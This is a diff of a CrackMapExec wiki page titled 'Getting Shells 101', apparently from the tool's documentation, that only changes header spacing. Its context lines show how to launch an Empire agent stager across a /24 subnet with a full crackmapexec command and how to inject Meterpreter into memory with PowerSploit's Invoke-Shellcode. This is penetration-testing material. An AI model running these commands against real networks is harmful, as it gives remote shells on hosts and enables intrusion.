@@ -1,7 +1,7 @@
-#Getting Shells 101
+# Getting Shells 101
 We all love shells and that's why CME makes it as easy as possible to get them! There really is something magical about shelling a /24
 
-#Empire Agent
+# Empire Agent
 We can use the ```empire_exec``` module to execute an Empire Agent's initial stager. In the background, the module connects to Empire's RESTful API, generates a launcher for the specified listener and executes it.
 
 - First setup an Empire listener:
@@ -50,7 +50,7 @@ password=abc123
 #~ crackmapexec 192.168.10.0/24 -u username -p password -M empire_exec -o LISTENER=test
 ```
 
-#Meterpreter
+# Meterpreter
 We can use the ```metinject``` module to directly inject meterpreter into memory using [PowerSploit's](https://github.com/PowerShellMafia/PowerSploit) ```Invoke-Shellcode.ps1``` script.
 
 - First setup your handler:
